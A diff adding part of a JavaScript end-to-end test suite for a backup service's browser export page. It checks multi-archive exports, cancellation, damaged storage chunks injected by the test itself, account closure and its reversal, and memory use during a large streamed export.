+      same(archive.index.archive, { number, of: archives }, `numbering of archive ${number}`);
+      Object.assign(collected, withoutRoot(archive.entries));
+      indexes.push(archive.index);
+    }
+    await shot(session.page, "batches-half");
+    judge(session.page);
+  } finally {
+    await session.browser.close();
+  }
+  // Another day, another browser: the same plan, on with number 3.
+  session = await open("", {}, { before: NO_PICKER });
+  try {
+    await unlock(session.page, account);
+    same(await plan(session.page, "current", "archives"), archives, "archives when planned again");
+    for (let number = 3; number <= archives; number++) {
+      const saved = await saveArchive(session.browser, session.page, number);
+      same(saved.state, "saved", `archive ${number} (${saved.text})`);
+      const archive = await readArchive(saved.file);
+      same(archive.index.complete, true, `completeness of archive ${number}`);
+      Object.assign(collected, withoutRoot(archive.entries));
+      indexes.push(archive.index);
+    }
+    judge(session.page);
+  } finally {
+    await session.browser.close();
+  }
+  same(collected, source, "the files of all archives together");
+  same(indexes.flatMap((index) => index.entries.map((entry) => entry.version_id)).sort(), (await history(account)).map((version) => version.version).sort(), "versions in the archives' indexes");
+  log(`${archives} archives, each read by unzip and zipfile on its own, saved in two sittings: together every file of the account, hashes equal`);
+  log("a 300 MiB file, larger than the 256 MiB limit, came in an archive of its own");
+}
+
+// W06: Cancel stops the work and gives the lease back, and nothing is called saved.
+async function cancel() {
+  const account = await claim("web-cancel");
+  for (const name of ["a", "b", "c", "d"]) await writeLarge(account, `${name}.bin`, 60 * MIB, name);
+  await backUp(account);
+  const leases = () => sql("SELECT COUNT(*) FROM read_leases WHERE expires_at > UNIX_TIMESTAMP()");
+  const { browser, page } = await open();
+  try {
+    await unlock(page, account);
+    same(await plan(page, "current", "archives"), 1, "archives");
+    same(await leases(), "0", "read leases before the export");
+    const finished = browser.finished.length;
+    await page.click(`[data-save="1"]`);
+    await page.until(`/ [1-9]\\d*(\\.\\d)? MiB written/.test(document.getElementById("export-progress-text")?.textContent ?? "")`, "the export to be under way", 120);
+    same(await leases(), "1", "read leases during the export");
+    await shot(page, "export-running");
+    await page.click("#cancel-export");
+    await page.until(`document.querySelector('[data-archive="1"]').dataset.status === "cancelled"`, "the export to stop", 30);
+    const requests = page.requests.length;
+    const text = await page.evaluate(`document.querySelector('[data-archive="1"]').innerText`);
+    ensure(text.includes("Cancelled. Nothing was saved."), `the page says: ${text}`);
+    ensure(!/Saved:/.test(text), "a cancelled export is called saved");
+    same(await leases(), "0", "read leases after Cancel");
+    await sleep(2000);
+    same(page.requests.length, requests, "requests two seconds after Cancel");
+    same(browser.finished.length, finished, "downloads of a cancelled export");
+    await shot(page, "export-cancelled");
+    // The worker is free again: the same archive, to its end.
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "saved", `the archive after a cancelled try (${saved.text})`);
+    same(withoutRoot((await readArchive(saved.file)).entries), await hashesBelow(account.source), "files of the archive saved after the cancelled try");
+    same(await leases(), "0", "read leases after the export");
+    log("Cancel during a 240 MiB export: no request after it, the read lease given back, nothing downloaded, nothing called saved; the next try exports everything");
+
+    // Lock in the middle of an archive ends it the same way: nothing half-made is saved.
+    const ended = browser.finished.length;
+    await page.click(`[data-save="1"]`);
+    await page.until(`/ [1-9]\\d*(\\.\\d)? MiB written/.test(document.getElementById("export-progress-text")?.textContent ?? "")`, "the second export to be under way", 120);
+    await page.click(`[data-nav="lock"]`);
+    await page.until(`document.documentElement.dataset.state === "locked"`, "locked", 30);
+    await sleep(2000);
+    same(browser.finished.length, ended, "downloads of an export ended by Lock");
+    same(await leases(), "0", "read leases after Lock");
+    log("Lock during an export: nothing downloaded, the read lease given back");
+    judge(page);
+  } finally {
+    await browser.close();
+  }
+}
+
+// W12: a lost and a damaged object are that file's loss, said by name.
+async function broken() {
+  const account = await claim("web-broken");
+  for (const name of ["a", "b", "c", "d"]) await write(account, `${name}.bin`, randomBytes(2_500_000));
+  await write(account, "small.txt", "untouched\n");
+  await backUp(account);
+  const source = await hashesBelow(account.source);
+  const eventsBefore = await sql("SELECT COUNT(*) FROM lifecycle_events");
+  const { repository_id: repository } = await (await fetch(`${options.base}/api/v1/accounts?alias=${account.alias}`)).json();
+  // The two largest chunks of this repository: one is deleted, one gets other bytes in its middle.
+  const chunks = (await inStorage(`find /var/lib/bakkit/storage/objects/${repository}/1 -type f -size +400k -exec ls -l {} + | sort -k5 -rn | head -2 | awk '{ print $NF }'`)).split("\n");
+  same(chunks.length, 2, "large chunks in storage");
+  await inStorage(`rm '${chunks[0]}' && printf 'damaged-by-the-test' | dd of='${chunks[1]}' bs=1 seek=1000 conv=notrunc 2>/dev/null`);
+
+  const { browser, page } = await open();
+  try {
+    await unlock(page, account);
+    same(await plan(page, "current", "archives"), 1, "archives");
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "problems", `an export over lost objects (${saved.text})`);
+    ensure(saved.text.includes("NOT complete") && !saved.text.includes("Saved:"), `the page says: ${saved.text}`);
+    const named = await page.evaluate(`[...document.querySelectorAll("[data-failure]")].map((item) => item.dataset.failure)`);
+    const archive = await readArchive(saved.file);
+    const files = withoutRoot(archive.entries);
+    const really = Object.keys(source).filter((path) => files[path] !== source[path]).sort();
+    ensure(really.length >= 1 && really.length <= 2, `files that came out wrong: ${really}`);
+    same(named.map((path) => path.slice(path.indexOf("/") + 1)).sort(), really, "files the page names as not whole");
+    same(archive.index.complete, false, "the index's completeness");
+    same(archive.index.entries.filter((entry) => entry.result !== "exported").map((entry) => entry.original_path).sort(), really, "files the index names as not whole");
+    for (const path of really) ensure(`${path}.bakkit-incomplete.txt` in files, `no note beside ${path}`);
+    for (const path of Object.keys(source)) if (!really.includes(path)) same(files[path], source[path], `content of ${path}`);
+    await shot(page, "export-problems");
+    log(`one chunk deleted and one damaged on the server: the export names ${really.join(" and ")} as not whole, in the page and in the index, and says it is NOT complete; the other files are whole`);
+
+    // One of them by itself: no download, and the page says why.
+    const versions = await history(account);
+    await show(page, "files");
+    const finished = browser.finished.length;
+    await page.click(`[data-download="${versions.find((version) => version.path === really[0]).version}"]`);
+    await page.until(`document.getElementById("notice") !== null`, "the answer to the download");
+    ensure((await page.text("#notice")).includes("could not be downloaded"), `the page says: ${await page.text("#notice")}`);
+    same(browser.finished.length, finished, "downloads of a file that cannot be read");
+    // Nothing of this closes or changes the account.
+    const account_state = (await status(account)).account_state;
+    same(account_state, "active", "account state after the failures");
+    same(await sql("SELECT COUNT(*) FROM lifecycle_events"), eventsBefore, "lifecycle events after the failures");
+    log("the file by itself is not downloaded and the page says why; the account is active and no lifecycle event was recorded");
+
+    // A file whose record is lost is not in the list, and the page says that one is missing.
+    await write(account, "record-lost.txt", "its record goes missing\n");
+    await backUp(account);
+    const record = await inStorage(`ls -t /var/lib/bakkit/storage/objects/${repository}/2/*/* | head -1`);
+    await inStorage(`rm '${record}'`);
+    await page.click(`[data-nav="reload"]`);
+    await page.until(
+      `[...document.querySelectorAll("#view .banner.bad")].some((banner) => banner.textContent.startsWith("The record of 1 file cannot be read"))`,
+      "the page to say that the record of one file cannot be read",
+      60,
+    );
+    ensure(!(await page.text("#view")).includes("record-lost.txt"), "a file whose record is lost is listed as if it could be restored");
+    await shot(page, "record-lost");
+    await show(page, "history");
+    ensure((await page.text("#view")).includes("record cannot be read"), "History does not mark the file whose record cannot be read");
+    log("a file whose record was deleted on the server is missing from Files, which says that one file cannot be shown, and is in History as a record that cannot be read");
+    judge(page);
+  } finally {
+    await browser.close();
+  }
+}
+
+// W09, W10, W11: with the address, the name and the words alone: everything out, closure, and back.
+async function exit() {
+  const account = await claim("web-exit");
+  await write(account, "letters/one.txt", "one\n");
+  await write(account, "letters/two.txt", "two, first\n");
+  await write(account, "photo.bin", randomBytes(1_500_000));
+  await backUp(account);
+  await write(account, "letters/two.txt", "two, second\n");
+  await backUp(account);
+  const older = (await history(account)).find((version) => version.path === "letters/two.txt");
+  await bakkit(account, "remove-version", [options.base, older.version]);
+  const source = await hashesBelow(account.source);
+  // The computer is gone: its files, the device key, the program's state.
+  await rm(account.source, { recursive: true });
+  await rm(account.state, { recursive: true });
+
+  let session = await open();
+  try {
+    const { browser, page } = session;
+    await unlock(page, account);
+    same(await plan(page, "current", "archives"), 1, "archives");
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "saved", `the export (${saved.text})`);
+    same(withoutRoot((await readArchive(saved.file)).entries), source, "W09: files recovered with the words alone");
+    log("W09: device state and files deleted; address, name and words alone gave every file back, hashes equal");
+
+    // W10: the export closed nothing.
+    await show(page, "account");
+    same((await status(account)).account_state, "active", "W10: account state after the export");
+    ensure(await page.exists("#close-account"), "the account page does not offer closing");
+    same(await page.exists("#closure-banner"), false, "a closure banner after an export");
+    await shot(page, "account");
+    await page.click("#close-account");
+    await page.until(`document.getElementById("dialog").open`, "the closure dialog");
+    const earliest = await page.text("#close-earliest");
+    const shownTime = /before (\d{4}-\d\d-\d\d \d\d:\d\d) UTC/.exec(earliest)?.[1];
+    ensure(shownTime !== undefined && earliest.includes("30 days"), `the dialog says: ${earliest}`);
+    ensure((await page.text("#close-identity")).includes(`"${account.alias}" on ${options.base}`), "the dialog does not name the account and the server");
+    await shot(page, "close-dialog");
+    // Without the words and the tick nothing happens.
+    await page.click("#dialog-confirm");
+    await sleep(500);
+    same(await page.evaluate(`document.getElementById("dialog").open`), true, "the dialog after Confirm without words");
+    same((await status(account)).account_state, "active", "account state after Confirm without words");
+    await confirmWithWords(page, account, { acknowledge: true });
+    await page.until(`document.getElementById("closure-banner") !== null`, "the closure banner", 60);
+    const closing = await status(account);
+    same(closing.account_state, "closure_pending", "W10: account state after the confirmed closure");
+    const serverTime = closing.closure_removal_not_before.slice(0, 16);
+    ensure((await page.text("#closure-pending")).includes(`${serverTime} UTC`), `the page does not show the server's removal time ${serverTime}`);
+    const drift = Math.abs(Date.parse(`${shownTime}:00Z`) - Date.parse(`${serverTime}:00Z`));
+    ensure(drift <= 120_000, `the dialog announced ${shownTime}, the server set ${serverTime}`);
+    same(await page.exists("#close-account"), false, "Close offered again while a closure is pending");
+    await shot(page, "closure-pending");
+    log(`W10: the export closed nothing; closure took its own dialog with the words and a tick, which announced ${shownTime} UTC, and the server set ${serverTime}`);
+    judge(page);
+  } finally {
+    await session.browser.close();
+  }
+
+  // W11: a browser that has never seen the account.
+  session = await open();
+  try {
+    const { browser, page } = session;
+    await unlock(page, account);
+    ensure(await page.exists("#closure-banner"), "a fresh browser does not show the pending closure");
+    same(await plan(page, "history", "archives"), 1, "archives");
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "saved", `the export during the closure (${saved.text})`);
+    const archive = await readArchive(saved.file);
+    same(withoutRoot(archive.entries), source, "files exported during the closure");
+    same(Object.keys(archive.entries).filter((name) => name.startsWith("_history/")).length, 1, "older versions exported during the closure");
+    // Keeping one version first offers to cancel the closure.
+    await show(page, "pending");
+    await page.click(`[data-hold="${older.version}"]`);
+    await page.until(`document.getElementById("dialog").open`, "the dialog");
+    same(await page.text("#dialog-title"), "Cancel the account closure first", "what Keep offers during a closure");
+    same(await page.exists("#dialog-words"), false, "words asked before the user chose to cancel the closure");
+    await shot(page, "closure-first");
+    await page.click("#dialog-confirm");
+    await page.until(`document.getElementById("dialog-title")?.textContent === "Cancel the account closure"`, "the cancellation dialog");
+    await confirmWithWords(page, account);
+    await page.until(`document.getElementById("notice")?.textContent.startsWith("Account closure cancelled. Existing backups are available.")`, "the cancellation's confirmation", 60);
+    same((await status(account)).account_state, "active", "W11: account state after the cancellation");
+    same(await page.exists("#closure-banner"), false, "the closure banner after the cancellation");
+    await shot(page, "closure-cancelled");
+    // Now the version can be kept.
+    await show(page, "pending");
+    await page.click(`[data-hold="${older.version}"]`);
+    await page.until(`document.getElementById("dialog-title")?.textContent === "Keep this version"`, "the keep dialog");
+    await confirmWithWords(page, account);
+    await page.until(`document.querySelector('[data-pending="${older.version}"]')?.dataset.state === "held"`, "the version to be held", 60);
+    same((await history(account)).find((version) => version.version === older.version).state, "held", "state of the kept version on the server");
+    log("W11: a fresh browser unlocked the closing account, exported its history, was offered the cancellation first when asked to keep a version, cancelled, and then kept the version");
+    judge(page);
+  } finally {
+    await session.browser.close();
+  }
+}
+
+// W03: 5 GiB written straight into a file, within the memory budget.
+function large() {
+  return streamed("web-large", { big: 4352 * MIB, medium: 700 * MIB, small: 700 * 1024 }, 256 * MIB);
+}
+
+// The same way of saving with an account of 150 MiB, as the quick answer
+// to whether writing into a file works at all. No budget: Chrome's own
+// memory moves by more than this export takes.
+function stream() {
+  return streamed("web-stream", { big: 96 * MIB, medium: 48 * MIB, small: 64 * 1024 }, null);
+}
+
+async function streamed(alias, sizes, budget) {
+  const account = await claim(alias);
+  await writeLarge(account, "the-largest.bin", sizes.big, "big");
+  await writeLarge(account, "medium.bin", sizes.medium, "medium");
+  for (let number = 0; number < 100; number++) await writeLarge(account, `many/file-${String(number).padStart(3, "0")}.bin`, sizes.small, `small-${number}`);
+  const gib = (bytes) => `${(bytes / MIB / 1024).toFixed(2)} GiB`;
+  const started = Date.now();
+  await backUp(account);
+  log(`backed up ${gib(sizes.big + sizes.medium + 100 * sizes.small)} in ${Math.round((Date.now() - started) / 1000)} s`);
+  const source = await hashesBelow(account.source);
+  await rm(account.source, { recursive: true });
+  // What the native client restores, as the measure.
+  const restored = join(account.directory, "restored");
+  await bakkit(account, "restore", [options.base, restored]);
+  const [folder] = await readdir(restored);
+  const native = await hashesBelow(join(restored, folder));
+  await rm(restored, { recursive: true });
+  same(native, source, "what the native client restores");
+
+  // Headless Chrome shows no picker. The page gets a file of the origin's
+  // private file system in its place: the same kind of handle, written the
+  // same way.
+  const picker = `window.showSaveFilePicker = async () => (await navigator.storage.getDirectory()).getFileHandle("export.zip", { create: true });`;
+  const { browser, page } = await open("", {}, { before: picker });
+  try {
+    await unlock(page, account);
+    same(await plan(page, "current", "stream"), 1, "archives when written straight into a file");
+    await sleep(3000);
+    const baseline = await browser.memory();
+    let peak = baseline;
+    let sampling = true;
+    const sampler = (async () => {
+      while (sampling) {
+        peak = Math.max(peak, await browser.memory());
+        await sleep(500);
+      }
+    })();
+    const began = Date.now();
+    const saved = await saveArchive(browser, page, 1, 3600, { download: false });
+    sampling = false;
+    await sampler;
+    const seconds = Math.round((Date.now() - began) / 1000);
+    same(saved.state, "saved", `the export (${saved.text})`);
+    const above = peak - baseline;
+    log(`exported in ${seconds} s; memory of Chrome and all its processes: ${Math.round(baseline / MIB)} MiB before, ${Math.round(peak / MIB)} MiB at its highest, ${Math.round(above / MIB)} MiB above`);
+    ensure(budget === null || above < budget, `the export took ${Math.round(above / MIB)} MiB above the baseline; the budget is ${budget / MIB} MiB`);
+    await shot(page, "large-saved");
+    // Out of the private file system as a download, which the browser copies without the page.
+    const download = await browser.download(
+      () =>
+        page.evaluate(
+          `(async () => {
+            const file = await (await (await navigator.storage.getDirectory()).getFileHandle("export.zip")).getFile();
+            const link = document.createElement("a");
+            link.href = URL.createObjectURL(file);
+            link.download = "export.zip";
+            document.body.appendChild(link);
+            link.click();
+          })()`,
+          { userGesture: true },
+        ),
+      1800,
+    );
+    same(download.state, "completed", "copy of the archive out of the browser");
+    const archive = await readArchive(download.path);
+    same(withoutRoot(archive.entries), native, "files of the archive against the native restore");
+    same(archive.index.complete, true, "the index's completeness");
+    log(`the archive of ${(await stat(download.path)).size} bytes is read by unzip and zipfile; all ${Object.keys(native).length} files, one of ${gib(sizes.big)} among them, equal the native restore`);
+    await rm(download.path);
+    judge(page);
+  } finally {
+    await browser.close();
+  }
+}
+
+const all = { browse, lock, history: wholeHistory, injection, batches, cancel, broken, exit, stream, large };
+let failed = 0;
+for (const name of checks) {
+  if (!(name in all)) usage();
+  console.log(`${name}:`);
+  try {
+    await all[name]();
+    console.log(`PASS ${name}`);
+  } catch (error) {
+    failed += 1;
+    console.log(`FAIL ${name}: ${error.message}`);
+    for (const line of lastPage?.complaints ?? []) console.log(`  the page complained: ${line}`);
+  }
+}
+await rm(downloads, { recursive: true, force: true });
+process.exit(failed === 0 ? 0 : 1);
